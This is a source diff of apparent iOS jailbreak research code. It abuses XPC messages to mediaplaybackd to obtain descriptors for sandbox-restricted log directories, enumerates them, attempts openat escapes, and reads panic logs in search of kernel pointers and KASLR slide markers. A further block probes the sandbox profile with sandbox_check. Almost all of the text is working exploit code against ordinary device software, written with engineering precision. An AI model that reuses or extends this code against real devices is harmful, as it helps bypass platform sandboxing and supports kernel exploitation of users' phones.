+                if (!c88_url) return -1;
+
+                void *c88_msg = NULL;
+                if (c88_fBasic(0x4375726c, 0, &c88_msg) != 0 || !c88_msg) {
+                    c88_say([NSString stringWithFormat:@"JB88-C: [%@] FigXPCCreateBasicMessage(Curl) failed", c88_tag], NO);
+                    return -1;
+                }
+                c88_fSetURL(c88_msg, "CreationURL", (void *)(__bridge CFURLRef)c88_url);
+                if (c88_xSetU64) c88_xSetU64(c88_msg, "FileOpenOptions", 0);
+
+                dispatch_semaphore_t c88_sem = dispatch_semaphore_create(0);
+                __block void *c88_slot = NULL;   // dictionary ONLY
+                c88_xSendReply(c88_conn, c88_msg, NULL, ^(void *c88_o) {
+                    if (c88_o) {
+                        void *c88_tp = c88_xGetType(c88_o);
+                        const char *c88_n = c88_tp ? c88_xTypeName(c88_tp) : NULL;
+                        if (c88_n && strcmp(c88_n, "dictionary") == 0) {
+                            c88_xRetain(c88_o);
+                            c88_slot = c88_o;
+                        }
+                    }
+                    dispatch_semaphore_signal(c88_sem);
+                });
+                long c88_w = dispatch_semaphore_wait(c88_sem, dispatch_time(DISPATCH_TIME_NOW, 5LL * NSEC_PER_SEC));
+                c88_xRelease(c88_msg);
+                c88_xpc_calls++;
+
+                if (c88_w != 0) {
+                    // Do NOT read c88_slot here: the handler may still be running.
+                    c88_consec_timeout++;
+                    c88_say([NSString stringWithFormat:@"JB88-C: [%@] XPC TIMEOUT (%d consecutive) %@",
+                             c88_tag, c88_consec_timeout, c88_path], NO);
+                    return -1;
+                }
+                c88_consec_timeout = 0;
+
+                void *c88_rp = c88_slot;
+                if (!c88_rp) {
+                    c88_say([NSString stringWithFormat:@"JB88-C: [%@] no dictionary reply %@", c88_tag, c88_path], NO);
+                    return -1;
+                }
+
+                void *c88_det = c88_xGetVal(c88_rp, "ByteStreamDetails");
+                if (!c88_det) {
+                    int64_t c88_err = c88_xGetI64 ? c88_xGetI64(c88_rp, ".ErrorReturn") : 0;
+                    NSString *c88_mean = @"unknown";
+                    if (c88_err == -12203)      c88_mean = @"EXISTS_BUT_FORBIDDEN";
+                    else if (c88_err == -17913) c88_mean = @"NOT_FOUND_OR_BLOCKED";
+                    c88_say([NSString stringWithFormat:@"JB88-C: [%@] no-stream err=%lld (%@) %@",
+                             c88_tag, (long long)c88_err, c88_mean, c88_path], NO);
+                    c88_xRelease(c88_rp);
+                    return -1;
+                }
+
+                uint64_t c88_oid = c88_xGetU64 ? c88_xGetU64(c88_det, "ObjectID") : 0;
+                int c88_fd = c88_xDupFd(c88_det, "FileDescriptor");
+
+                // Close the stream on the daemon side; our dup'd descriptor survives.
+                void *c88_md = NULL;
+                if (c88_fBasic(0x646f6f6d, c88_oid, &c88_md) == 0 && c88_md) {
+                    dispatch_semaphore_t c88_semd = dispatch_semaphore_create(0);
+                    c88_xSendReply(c88_conn, c88_md, NULL, ^(void *c88_o) {
+                        (void)c88_o;
+                        dispatch_semaphore_signal(c88_semd);
+                    });
+                    dispatch_semaphore_wait(c88_semd, dispatch_time(DISPATCH_TIME_NOW, 2LL * NSEC_PER_SEC));
+                    c88_xRelease(c88_md);
+                    c88_xpc_calls++;
+                }
+                c88_xRelease(c88_rp);
+
+                usleep(3000);   // watchdog yield between XPC round trips
+                return c88_fd;
+            };
+
+            // ═══ C1: leak a dirfd per directory and enumerate it ════════════
+            c88_note(@"JB88-C: --- C1: dirfd leak + fstat + dup + fdopendir + readdir ---");
+
+            NSArray *c88_dirlist = @[
+                @[@"crashrep", @"/private/var/mobile/Library/Logs/CrashReporter"],
+                @[@"retired",  @"/private/var/mobile/Library/Logs/CrashReporter/Retired"],
+                @[@"mlogs",    @"/private/var/mobile/Library/Logs"],
+                @[@"varlogs",  @"/private/var/logs"],
+                @[@"diag",     @"/private/var/db/diagnostics"],
+            ];
+
+            for (NSArray *c88_ent in c88_dirlist) {
+                if (isr_stopped()) break;
+
+                NSString *c88_tag  = c88_ent[0];
+                NSString *c88_path = c88_ent[1];
+
+                int c88_dirfd = c88_leak(c88_tag, c88_path);   // we own this descriptor
+                if (c88_dirfd < 0) continue;
+                c88_dirfds++;
+
+                struct stat c88_st;
+                memset(&c88_st, 0, sizeof(c88_st));
+                int c88_fr = fstat(c88_dirfd, &c88_st);
+                BOOL c88_isdir = (c88_fr == 0) && ((c88_st.st_mode & S_IFMT) == S_IFDIR);
+                c88_note([NSString stringWithFormat:@"JB88-C: [%@] fd=%d fstat=%d fmt=0%o isdir=%@ %@",
+                          c88_tag, c88_dirfd, c88_fr, (unsigned)(c88_st.st_mode & S_IFMT),
+                          c88_isdir ? @"YES" : @"NO", c88_path]);
+
+                if (!c88_isdir) {
+                    c88_say([NSString stringWithFormat:@"JB88-C: [%@] not S_IFDIR, skipping enumeration", c88_tag], NO);
+                    close(c88_dirfd);           // exactly one close, early exit
+                    continue;
+                }
+
+                // FD LIFECYCLE, decided statically — no runtime liveness probe.
+                //   c88_dirfd : the leaked descriptor. Ours for the whole
+                //               iteration; used by fstat and by the C2 openat
+                //               calls; closed exactly once at the bottom of the
+                //               iteration and on each early exit above/below.
+                //   c88_dupfd : a dup made BEFORE fdopendir. fdopendir takes
+                //               ownership on SUCCESS, so closedir() is then the
+                //               only disposal. On FAILURE fdopendir does not
+                //               touch it, so close() is the only disposal.
+                // Neither descriptor is ever closed twice and neither is used
+                // after its single close.
+                int c88_dupfd = dup(c88_dirfd);
+                if (c88_dupfd < 0) {
+                    int c88_de1 = errno;
+                    c88_say([NSString stringWithFormat:@"JB88-C: [%@] dup failed errno=%d (%s)",
+                             c88_tag, c88_de1, strerror(c88_de1)], NO);
+                    close(c88_dirfd);
+                    continue;
+                }
+
+                // fdopendir() reads from the descriptor's CURRENT offset where
+                // opendir() would rewind first. This fd was opened by another
+                // process, so rewind defensively before handing it over.
+                lseek(c88_dupfd, 0, SEEK_SET);
+
+                DIR *c88_dp = fdopendir(c88_dupfd);
+                if (!c88_dp) {
+                    int c88_e = errno;
+                    close(c88_dupfd);           // unconditional: ownership never transferred
+                    c88_say([NSString stringWithFormat:@"JB88-C: [%@] fdopendir FAILED errno=%d (%s)",
+                             c88_tag, c88_e, strerror(c88_e)], NO);
+                    close(c88_dirfd);
+                    continue;
+                }
+                // c88_dupfd now belongs to c88_dp. Never close() it, only closedir().
+
+                NSMutableArray *c88_names = [NSMutableArray array];
+                struct dirent *c88_de = NULL;
+                int c88_seen = 0;
+                while (c88_seen < 200 && (c88_de = readdir(c88_dp)) != NULL) {
+                    c88_seen++;
+                    if ((c88_seen & 63) == 0) {
+                        usleep(500);
+                        if (isr_stopped()) break;
+                    }
+                    if (c88_de->d_name[0] == '.' &&
+                        (c88_de->d_name[1] == '\0' ||
+                         (c88_de->d_name[1] == '.' && c88_de->d_name[2] == '\0'))) continue;
+                    NSString *c88_nm = [NSString stringWithUTF8String:c88_de->d_name];
+                    if (!c88_nm) continue;
+                    [c88_names addObject:c88_nm];
+                    c88_say([NSString stringWithFormat:@"JB88-C: [%@] entry dtype=%u %@",
+                             c88_tag, (unsigned)c88_de->d_type, c88_nm], NO);
+                }
+                closedir(c88_dp);     // closes c88_dupfd, exactly once
+                c88_dp = NULL;
+
+                c88_dirs++;
+                c88_entries += (int)[c88_names count];
+                c88_note([NSString stringWithFormat:@"JB88-C: [%@] ENUMERATED %lu names (scanned %d)",
+                          c88_tag, (unsigned long)[c88_names count], c88_seen]);
+                results[[NSString stringWithFormat:@"c_dir_%@", c88_tag]] = [c88_names copy];
+
+                // ═══ C2: the refuted premise, tested once, cheaply ══════════
+                // openat() relative to an inherited dirfd reaches open1() via
+                // open1at(), and vn_open_auth() still calls
+                // mac_vnode_check_open() against OUR label on the fully resolved
+                // vnode. EPERM/EACCES is the expected result. Logged either way
+                // with the exact errno: a success would contradict the source
+                // reading and would be the single most significant result here.
+                int c88_picked = 0;
+                for (NSString *c88_nm in c88_names) {
+                    if (isr_stopped()) break;
+
+                    BOOL c88_int = ([c88_nm hasSuffix:@".ips"] ||
+                                    [c88_nm hasSuffix:@".panic"] ||
+                                    [c88_nm containsString:@"panic"] ||
+                                    [c88_nm containsString:@"Panic"] ||
+                                    [c88_nm containsString:@"Kernel"]);
+                    if (!c88_int) continue;
+
+                    NSString *c88_full = [c88_path stringByAppendingPathComponent:c88_nm];
+                    if ([c88_interesting count] < 20) [c88_interesting addObject:c88_full];
+
+                    if (c88_picked >= 5) continue;
+                    c88_picked++;
+                    c88_openat_tried++;
+
+                    errno = 0;
+                    int c88_ffd = openat(c88_dirfd, [c88_nm UTF8String], O_RDONLY);
+                    int c88_oerr = errno;
+                    if (c88_ffd < 0) {
+                        c88_say([NSString stringWithFormat:@"JB88-C: openat DENIED errno=%d (%s) %@",
+                                 c88_oerr, strerror(c88_oerr), c88_nm], NO);
+                    } else {
+                        c88_openat_ok++;
+                        c88_say([NSString stringWithFormat:@"JB88-C: *** openat SUCCEEDED fd=%d errno=%d %@ ***",
+                                 c88_ffd, c88_oerr, c88_nm], YES);
+                        c88_say(@"JB88-C: *** SIGNIFICANT: contradicts the vn_open_auth source reading ***", YES);
+                        close(c88_ffd);
+                    }
+                }
+
+                close(c88_dirfd);     // the raw leaked fd, closed exactly once
+            }
+
+            c88_note([NSString stringWithFormat:@"JB88-C: C1/C2 done. dirfds=%d dirs=%d entries=%d openat %d/%d ok",
+                      c88_dirfds, c88_dirs, c88_entries, c88_openat_ok, c88_openat_tried]);
+
+            // ═══ C3: re-leak each discovered name by ABSOLUTE PATH ══════════
+            // The half that respects the refutation: mediaplaybackd performs the
+            // open under its own profile, so no path check of ours is involved.
+            c88_note(@"JB88-C: --- C3: re-leak discovered names by absolute path ---");
+
+            NSArray *c88_markers = @[@"Kernel slide",
+                                     @"Kernel text base",
+                                     @"KernelCache slide",
+                                     @"KernelCache base",
+                                     @"Kernel text exec slide",
+                                     @"Kernel text exec base"];
+
+            // 256 KiB, not 4 KiB. A panic .ips is a one-line JSON metadata header
+            // followed by a second JSON object whose "panicString" holds the raw
+            // paniclog: panic(cpu N caller 0x...), Debugger message, Memory ID,
+            // OS release type, OS version, Kernel version, KernelCache UUID,
+            // Kernel UUID, Boot session UUID, iBoot version, secure boot, roots
+            // installed, Paniclog version — and only THEN the lines emitted by
+            // XNU panic_display_kernel_aslr() (osfmk/kern/debug.c) that this
+            // vector exists to find. Those sit well past 4 KiB, further once the
+            // embedded newlines are JSON-escaped. A 4 KiB window reported
+            // markers=0 on files that DO carry the slide, i.e. silently bad data
+            // on the one question the vector asks. 20 files x 256 KiB = 5 MB of
+            // pread across at most 20 syscalls; the word scan is pure memcpy.
+            const size_t c88_cap = 256 * 1024;
+            uint8_t *c88_buf = (uint8_t *)malloc(c88_cap);
+            if (!c88_buf) {
+                c88_note(@"JB88-C: malloc(256K) failed, skipping C3");
+            } else {
+                for (NSString *c88_fpath in c88_interesting) {
+                    if (isr_stopped()) break;
+                    if (c88_releak_tried >= 20) break;
+                    c88_releak_tried++;
+
+                    @autoreleasepool {
+                        NSString *c88_base = [c88_fpath lastPathComponent];
+                        int c88_rfd = c88_leak(c88_base, c88_fpath);
+                        if (c88_rfd >= 0) {
+                            struct stat c88_rst;
+                            memset(&c88_rst, 0, sizeof(c88_rst));
+                            int c88_rfr = fstat(c88_rfd, &c88_rst);
+                            if (c88_rfr == 0 && (c88_rst.st_mode & S_IFMT) == S_IFDIR) {
+                                c88_say([NSString stringWithFormat:@"JB88-C: [%@] is a directory, skipping pread", c88_base], NO);
+                                close(c88_rfd);
+                            } else {
+                                memset(c88_buf, 0, c88_cap);
+                                errno = 0;
+                                ssize_t c88_got = pread(c88_rfd, c88_buf, c88_cap, 0);
+                                int c88_perr = errno;
+                                close(c88_rfd);     // exactly one close on every C3 path
+
+                                // Clamp: every index below is derived from this
+                                // length, so it is forced into the buffer first.
+                                if (c88_got < 0) c88_got = -1;
+                                if (c88_got > (ssize_t)c88_cap) c88_got = (ssize_t)c88_cap;
+
+                                if (c88_got <= 0) {
+                                    c88_say([NSString stringWithFormat:@"JB88-C: [%@] got fd but pread=%zd errno=%d (%s)",
+                                             c88_base, c88_got, c88_perr, strerror(c88_perr)], NO);
+                                } else {
+                                    size_t c88_len = (size_t)c88_got;
+                                    if (c88_len > c88_cap) c88_len = c88_cap;
+
+                                    c88_releak_fds++;
+                                    c88_bytes_read += (int)c88_len;
+                                    c88_say([NSString stringWithFormat:@"JB88-C: [%@] RELEAK OK size=%lld read=%zu truncated=%@",
+                                             c88_base, (long long)c88_rst.st_size, c88_len,
+                                             ((off_t)c88_len < c88_rst.st_size) ? @"YES" : @"NO"], NO);
+
+                                    // first 64 bytes as hex
+                                    NSMutableString *c88_hex = [NSMutableString string];
+                                    size_t c88_hn = (c88_len < 64) ? c88_len : 64;
+                                    for (size_t c88_h = 0; c88_h < c88_hn; c88_h++) {
+                                        [c88_hex appendFormat:@"%02x", (unsigned)c88_buf[c88_h]];
+                                    }
+                                    c88_say([NSString stringWithFormat:@"JB88-C: [%@] hex64=%@", c88_base, c88_hex], NO);
+
+                                    // uint64_t word scan for kernel-shaped
+                                    // addresses, over the WHOLE region read.
+                                    int c88_fh = 0;
+                                    for (size_t c88_o = 0; c88_o + 8 <= c88_len; c88_o += 8) {
+                                        if ((c88_o & 0xFFFFu) == 0 && isr_stopped()) break;
+                                        uint64_t c88_wd = 0;
+                                        memcpy(&c88_wd, c88_buf + c88_o, 8);
+                                        uint64_t c88_top = c88_wd >> 40;
+                                        if (c88_top == 0xFFFFFEULL || c88_top == 0xFFFFFFULL) {
+                                            c88_fh++;
+                                            c88_kptr_hits++;
+                                            if (c88_fh <= 4) {
+                                                c88_say([NSString stringWithFormat:@"JB88-C: [%@] KPTR off=%zu w=0x%016llx",
+                                                         c88_base, c88_o, (unsigned long long)c88_wd], NO);
+                                            }
+                                        }
+                                    }
+                                    if (c88_fh > 4) {
+                                        c88_say([NSString stringWithFormat:@"JB88-C: [%@] (%d more KPTR words counted silently)",
+                                                 c88_base, c88_fh - 4], NO);
+                                    }
+
+                                    // ASCII marker scan over the WHOLE region,
+                                    // done on raw bytes so text encoding never
+                                    // matters: the .ips embeds the paniclog
+                                    // inside JSON and the labels come from XNU
+                                    // panic_display_kernel_aslr(). No marker is
+                                    // a substring of another, so no double count.
+                                    NSData *c88_d = [NSData dataWithBytesNoCopy:c88_buf
+                                                                         length:c88_len
+                                                                   freeWhenDone:NO];
+                                    for (NSString *c88_mk in c88_markers) {
+                                        if (isr_stopped()) break;
+                                        NSData *c88_md2 = [c88_mk dataUsingEncoding:NSASCIIStringEncoding];
+                                        if (!c88_md2) continue;
+                                        NSRange c88_rg = [c88_d rangeOfData:c88_md2
+                                                                    options:0
+                                                                      range:NSMakeRange(0, c88_len)];
+                                        if (c88_rg.location == NSNotFound) continue;
+
+                                        c88_markers_found++;
+                                        NSUInteger c88_ws = (c88_rg.location > 48) ? (c88_rg.location - 48) : 0;
+                                        NSUInteger c88_we = c88_rg.location + c88_rg.length + 192;
+                                        if (c88_we > c88_len) c88_we = c88_len;
+                                        if (c88_ws > c88_we) c88_ws = c88_we;
+
+                                        NSMutableString *c88_win = [NSMutableString string];
+                                        for (NSUInteger c88_wi = c88_ws; c88_wi < c88_we; c88_wi++) {
+                                            uint8_t c88_ch = c88_buf[c88_wi];
+                                            [c88_win appendFormat:@"%c",
+                                             (c88_ch >= 0x20 && c88_ch < 0x7f) ? (char)c88_ch : '.'];
+                                        }
+
+                                        c88_say([NSString stringWithFormat:@"JB88-C: *** MARKER '%@' at off=%lu in %@ ***",
+                                                 c88_mk, (unsigned long)c88_rg.location, c88_base], YES);
+                                        c88_say([NSString stringWithFormat:@"JB88-C: window=%@", c88_win], YES);
+                                        c88_say(@"JB88-C: CAVEAT: a panic log describes a boot session that has ALREADY ENDED.", YES);
+                                        c88_say(@"JB88-C: CAVEAT: KASLR is re-rolled every boot, so this slide is NOT the running kernel's.", YES);
+                                        c88_say(@"JB88-C: CAVEAT: recorded only as proof the channel works, never as a live slide.", YES);
+                                        if ([c88_evidence count] < 40) {
+                                            [c88_evidence addObject:[NSString stringWithFormat:@"%@|%@|%lu|%@",
+                                                                     c88_base, c88_mk,
+                                                                     (unsigned long)c88_rg.location, c88_win]];
+                                        }
+                                    }
+                                }
+                            }
+                        }
+                    }
+                }
+                free(c88_buf);          // reached on every path that allocated
+                c88_buf = NULL;
+            }
+
+            c88_note([NSString stringWithFormat:@"JB88-C: C3 done. releak %d/%d ok bytes=%d kptr=%d markers=%d",
+                      c88_releak_fds, c88_releak_tried, c88_bytes_read, c88_kptr_hits, c88_markers_found]);
+        }
+
+        // ── Tear down the one reused connection ────────────────────────────
+        // Cancel BEFORE release: releasing the last reference to a resumed,
+        // un-cancelled connection is an libxpc API misuse and aborts. If
+        // xpc_connection_cancel did not resolve, LEAK rather than abort. Pending
+        // reply handlers are safe across this: they touch only heap-promoted
+        // __block slots and by-value function pointers, and libxpc hands them
+        // XPC_ERROR_CONNECTION_INVALID, which every handler here tolerates.
+        if (c88_conn) {
+            if (c88_xCancel) {
+                c88_xCancel(c88_conn);
+                c88_xRelease(c88_conn);
+            } else {
+                c88_note(@"JB88-C: xpc_connection_cancel unresolved; connection leaked deliberately");
+            }
+            c88_conn = NULL;
+        }
+
+        // ── Vector C verdict and results ───────────────────────────────────
+        if (c88_go) {
+            if (c88_openat_ok > 0) {
+                c88_cverdict = [NSString stringWithFormat:@"C_OPENAT_ESCAPE_%d_of_%d",
+                                c88_openat_ok, c88_openat_tried];
+            } else if (c88_markers_found > 0) {
+                c88_cverdict = [NSString stringWithFormat:@"C_STALE_SLIDE_markers%d_files%d",
+                                c88_markers_found, c88_releak_fds];
+            } else if (c88_releak_fds > 0) {
+                c88_cverdict = [NSString stringWithFormat:@"C_RELEAK_OK_files%d_bytes%d_noMarkers",
+                                c88_releak_fds, c88_bytes_read];
+            } else if (c88_dirs > 0) {
+                c88_cverdict = [NSString stringWithFormat:@"C_ENUM_ONLY_dirs%d_entries%d",
+                                c88_dirs, c88_entries];
+            } else {
+                c88_cverdict = @"C_NO_DIRFD";
+            }
+        }
+
+        results[@"c_dirfds"]        = @(c88_dirfds);
+        results[@"c_dirs"]          = @(c88_dirs);
+        results[@"c_entries"]       = @(c88_entries);
+        results[@"c_openat_tried"]  = @(c88_openat_tried);
+        results[@"c_openat_ok"]     = @(c88_openat_ok);
+        results[@"c_releak_tried"]  = @(c88_releak_tried);
+        results[@"c_releak_fds"]    = @(c88_releak_fds);
+        results[@"c_bytes_read"]    = @(c88_bytes_read);
+        results[@"c_read_cap"]      = @(256 * 1024);
+        results[@"c_kptr_hits"]     = @(c88_kptr_hits);
+        results[@"c_markers_found"] = @(c88_markers_found);
+        results[@"c_xpc_calls"]     = @(c88_xpc_calls);
+        results[@"c_lines_quiet"]   = @(c88_quiet);
+        results[@"c_verdict"]       = c88_cverdict;
+        if ([c88_evidence count] > 0) results[@"c_evidence"] = [c88_evidence copy];
+
+        c88_note([NSString stringWithFormat:@"JB88-C: Verdict: %@", c88_cverdict]);
+        c88_note([NSString stringWithFormat:@"JB88-C: log budget %d/%d used, %d detail lines counted silently",
+                  c88_lines, c88_line_cap, c88_quiet]);
+        // ═══════════════════════ end VECTOR C ═══════════════════════════════
         // =====================================================================
-        // VERDICT
+        // VECTOR D: SANDBOX PROFILE INTROSPECTION via sandbox_check
+        //
+        // Purpose: separate "the sandbox denied this" from "the kernel rejected
+        // the argument". sandbox_check EVALUATES the profile; it performs no
+        // filesystem, mach or IOKit operation. Pure read-only introspection.
+        //
+        // Authoritative signature, read this session from
+        //   https://raw.githubusercontent.com/WebKit/WebKit/main/Source/WTF/wtf/spi/darwin/SandboxSPI.h
+        //   (which mirrors Apple's internal sandbox/private.h verbatim):
+        //     int sandbox_check(pid_t, const char *operation,
+        //                       enum sandbox_filter_type, ...);
+        // It is VARIADIC. On Apple arm64 the named args go in x0/x1/w2 and the
+        // variadic tail goes on the STACK. A fixed-arity typedef would place the
+        // filter argument in x3 and the callee would read stack garbage. The
+        // typedef below is variadic for exactly that reason, and is byte-for-byte
+        // the typedef already proven on device at IOSurfaceResearch.m:29758.
+        // The dlsym result is NULL-checked; its absence is itself a reported result.
+        //
+        // Headers required and already present at the top of this file:
+        //   <dlfcn.h> (dlsym/RTLD_DEFAULT), <unistd.h> (getpid/usleep).
+        //   errno/strerror arrive transitively via Foundation, as they already do
+        //   for the existing calls at lines 55989 and 56041.
+        //
+        // Every identifier below is prefixed d88_ because all four vector blocks
+        // are pasted into ONE function scope.
         // =====================================================================
-        NSString *verdict;
-        if (found_slide) {
-            verdict = [NSString stringWithFormat:@"KASLR_LEAK_0x%llx_files%d", found_slide, files_opened];
-        } else if (files_opened > 0) {
-            verdict = [NSString stringWithFormat:@"OPENAT_ESCAPE_files%d_bytes%d_dirs%d", files_opened, bytes_read, dirs_leaked];
-        } else if (dirs_leaked > 0) {
-            verdict = [NSString stringWithFormat:@"DIRFD_ONLY_dirs%d", dirs_leaked];
+        log(@"JB88-D: === Vector D: sandbox profile introspection (sandbox_check) ===");
+        log(@"JB88-D: Read-only: sandbox_check evaluates the profile, performs no operation");
+        isr_append_log(@"JB88-census.log", @"JB88-D: === Vector D: sandbox profile introspection (sandbox_check) ===");
+
+        typedef int (*d88_fn_sandbox_check)(pid_t, const char *, int, ...);
+        typedef struct { int gid; const char *op; int filter; const char *arg; } d88_case_t;
+
+        // enum sandbox_filter_type. NONE/PATH are the first two enumerators and
+        // GLOBAL_NAME is pinned to 2 by an explicit literal in SandboxSPI.h;
+        // LOCAL_NAME=3 follows by bracketing (GLOBAL_NAME=2 .. PREFERENCE_DOMAIN=6).
+        // IOKIT_CONNECTION=13 likewise follows from XPC_SERVICE_NAME=12 and
+        // SYSCALL_NUMBER=14 being explicit literals. IOKIT_CONNECTION -- NOT
+        // LOCAL_NAME -- is the filter that iokit-open takes; LOCAL_NAME filters
+        // mach LOCAL names, so evaluating iokit-open against it yields a uniform
+        // allow/error column that reads as a false positive. Since 13 is inferred
+        // rather than literal, every legacy iokit-open name below is probed under
+        // BOTH filters and the divergence tells us which one the iOS 27 profile
+        // actually understands. Measure, do not assume.
+        const int d88_FILTER_NONE             = 0;
+        const int d88_FILTER_PATH             = 1;
+        const int d88_FILTER_GLOBAL_NAME      = 2;
+        const int d88_FILTER_LOCAL_NAME       = 3;
+        const int d88_FILTER_IOKIT_CONNECTION = 13;
+
+        // Number of accounting groups. d88_groupName and the three counter arrays
+        // are all sized from this, and every index into them is clamped to it.
+        const int d88_NGROUPS = 6;
+
+        // Cap on detailed per-row log lines. Each log() drives a SwiftUI @State
+        // append plus a main-thread scrollTo, and each isr_append_log is an
+        // open/write/fsync/close. Past the cap we count silently and print one
+        // summary line.
+        const int d88_LOG_CAP = 40;
+
+        // Declared BEFORE any conditional so the verdict section can still read them.
+        int d88_available = 0;
+        int d88_calls = 0, d88_allowed = 0, d88_denied = 0, d88_errors = 0;
+        int d88_raw_calls = 0;          // actual sandbox_check invocations
+        int d88_stopped = 0;
+        int d88_logged = 0;
+        int d88_suppressed = 0;
+        int d88_baseline_rc = -99;
+        int d88_baseline_errno = 0;
+        int d88_baseline_expected_ok = 0;
+        int d88_no_report = 0;          // flag used for FILTERED rows
+        int d88_no_report_none = 0;     // flag used for FILTER_NONE rows
+        int d88_flag_dropped = 0;
+        int d88_flag_dropped_none = 0;
+        int d88_gAllow[6] = { 0, 0, 0, 0, 0, 0 };
+        int d88_gDeny[6]  = { 0, 0, 0, 0, 0, 0 };
+        int d88_gErr[6]   = { 0, 0, 0, 0, 0, 0 };
+        NSMutableDictionary *d88_map = [NSMutableDictionary dictionary];
+        NSString *d88_verdict = @"SBCHECK_NOT_RUN";
+        NSString *d88_mode = @"not-run";
+        pid_t d88_pid = getpid();
+
+        const char * const d88_groupName[6] = {
+            "baseline", "file-read-data", "file-read-metadata",
+            "mach-lookup", "iokit-open", "generic-none"
+        };
+
+        d88_fn_sandbox_check d88_sbcheck = (d88_fn_sandbox_check)dlsym(RTLD_DEFAULT, "sandbox_check");
+
+        if (!d88_sbcheck) {
+            // Absence is itself a result: no libsystem_sandbox export reachable.
+            log(@"JB88-D: sandbox_check NOT resolvable via dlsym(RTLD_DEFAULT) - skipping Vector D");
+            isr_append_log(@"JB88-census.log", @"JB88-D: sandbox_check ABSENT via dlsym(RTLD_DEFAULT)");
+            d88_verdict = @"SBCHECK_ABSENT";
+            d88_mode = @"absent";
         } else {
-            verdict = @"NO_DIRFD";
+            d88_available = 1;
+            log([NSString stringWithFormat:@"JB88-D: sandbox_check resolved @ %p (pid=%d)",
+                 (void *)d88_sbcheck, (int)d88_pid]);
+            isr_append_log(@"JB88-census.log",
+                           [NSString stringWithFormat:@"JB88-D: sandbox_check resolved @ %p (pid=%d)",
+                            (void *)d88_sbcheck, (int)d88_pid]);
+
+            // SANDBOX_CHECK_NO_REPORT is an exported CONST DATA symbol in
+            // libsystem_sandbox.dylib, not a compile-time macro -- confirmed from
+            // SandboxSPI.h: "extern const enum sandbox_filter_type
+            // SANDBOX_CHECK_NO_REPORT;". Its numeric value has NO primary source,
+            // so resolve it at runtime; fall back to the widely-repeated 1<<31 only
+            // if the symbol is absent. Either way the value is SELF-DECLARED and
+            // unverified, which is why it is validated empirically below.
+            const int *d88_nrp = (const int *)dlsym(RTLD_DEFAULT, "SANDBOX_CHECK_NO_REPORT");
+            if (d88_nrp) {
+                d88_no_report = *d88_nrp;
+                log([NSString stringWithFormat:@"JB88-D: SANDBOX_CHECK_NO_REPORT resolved, value=0x%08x",
+                     (unsigned)d88_no_report]);
+            } else {
+                d88_no_report = (int)0x80000000U;
+                log(@"JB88-D: SANDBOX_CHECK_NO_REPORT symbol absent - using unverified fallback 0x80000000");
+            }
+            d88_no_report_none = d88_no_report;
+
+            // -----------------------------------------------------------------
+            // Sanity baseline + NO_REPORT flag validation, on the FILTER_PATH path.
+            // Known-answer case: file-read-data on "/" -- this process reads through
+            // "/" constantly, so the profile answer is known to be ALLOW(0).
+            // The flag must be a transparent no-op. If flagged and unflagged
+            // disagree AT ALL -- including flipping allow<->deny with BOTH values
+            // non-negative, which a sign-only check would wave through -- then the
+            // bit is being read as part of the filter-type field on this OS and
+            // every filtered row would be answered against the wrong filter.
+            // Drop it on any disagreement whatever, not merely on an error.
+            // -----------------------------------------------------------------
+            errno = 0;
+            int d88_flagged = d88_sbcheck(d88_pid, "file-read-data", d88_FILTER_PATH | d88_no_report, "/");
+            int d88_flagged_errno = errno;
+            errno = 0;
+            int d88_plain = d88_sbcheck(d88_pid, "file-read-data", d88_FILTER_PATH, "/");
+            int d88_plain_errno = errno;
+
+            log([NSString stringWithFormat:@"JB88-D: baseline PATH file-read-data \"/\" flagged=%d(errno=%d) plain=%d(errno=%d)",
+                 d88_flagged, d88_flagged_errno, d88_plain, d88_plain_errno]);
+
+            if (d88_flagged != d88_plain) {
+                log([NSString stringWithFormat:@"JB88-D: NO_REPORT changes the PATH verdict (flagged=%d plain=%d) - flag is NOT transparent, dropping it",
+                     d88_flagged, d88_plain]);
+                d88_no_report = 0;
+                d88_flag_dropped = 1;
+                // Keep the UNFLAGGED result: it is the trustworthy one, and the
+                // errno recorded must be the one belonging to the rc kept.
+                d88_baseline_rc = d88_plain;
+                d88_baseline_errno = d88_plain_errno;
+            } else {
+                d88_baseline_rc = d88_flagged;
+                d88_baseline_errno = d88_flagged_errno;
+            }
+            d88_baseline_expected_ok = (d88_baseline_rc == 0) ? 1 : 0;
+            if (!d88_baseline_expected_ok) {
+                log([NSString stringWithFormat:@"JB88-D: WARNING known-answer baseline did not return ALLOW (rc=%d errno=%d) - treat the whole matrix with suspicion",
+                     d88_baseline_rc, d88_baseline_errno]);
+            }
+
+            // -----------------------------------------------------------------
+            // The flag must be validated SEPARATELY for SANDBOX_FILTER_NONE. That
+            // is a different dispatch path inside libsandbox: if it compares the
+            // filter field for equality instead of masking the flag off first,
+            // NONE|0x80000000 is an unknown filter and the entire unfiltered group
+            // returns -1 and gets misread as "the profile does not know these
+            // operations". Never OR the flag into FILTER_NONE without confirming
+            // it survived validation FOR THAT FILTER TYPE.
+            // -----------------------------------------------------------------
+            errno = 0;
+            int d88_none_flagged = d88_sbcheck(d88_pid, "file-read-data", d88_FILTER_NONE | d88_no_report_none);
+            int d88_none_flagged_errno = errno;
+            errno = 0;
+            int d88_none_plain = d88_sbcheck(d88_pid, "file-read-data", d88_FILTER_NONE);
+            int d88_none_plain_errno = errno;
+
+            log([NSString stringWithFormat:@"JB88-D: baseline NONE file-read-data flagged=%d(errno=%d) plain=%d(errno=%d)",
+                 d88_none_flagged, d88_none_flagged_errno, d88_none_plain, d88_none_plain_errno]);
+
+            if (d88_none_flagged != d88_none_plain) {
+                log(@"JB88-D: NO_REPORT not transparent on the FILTER_NONE path - dropping it for unfiltered rows");
+                d88_no_report_none = 0;
+                d88_flag_dropped_none = 1;
+            } else if (d88_flag_dropped) {
+                // Conservative "if unsure" rule: the flag already proved itself
+                // non-transparent on another filter type, so do not trust it here
+                // either, even though this pair happened to agree.
+                log(@"JB88-D: NO_REPORT failed PATH validation - dropping it for unfiltered rows too (conservative)");
+                d88_no_report_none = 0;
+                d88_flag_dropped_none = 1;
+            }
+
+            // Raw syscalls and logical results are counted separately so that
+            // calls == allowed + denied + errors stays true and the ALL_ERROR
+            // branch below stays reachable. Four real invocations above, but
+            // exactly ONE classified baseline outcome.
+            d88_raw_calls += 4;
+            d88_calls += 1;
+            if (d88_baseline_rc == 0) { d88_allowed++; d88_gAllow[0]++; }
+            else if (d88_baseline_rc == 1) { d88_denied++; d88_gDeny[0]++; }
+            else { d88_errors++; d88_gErr[0]++; }
+
+            // Key schema, used for EVERY row including this baseline one:
+            //   "<operation>|<argument>@f<filter>"
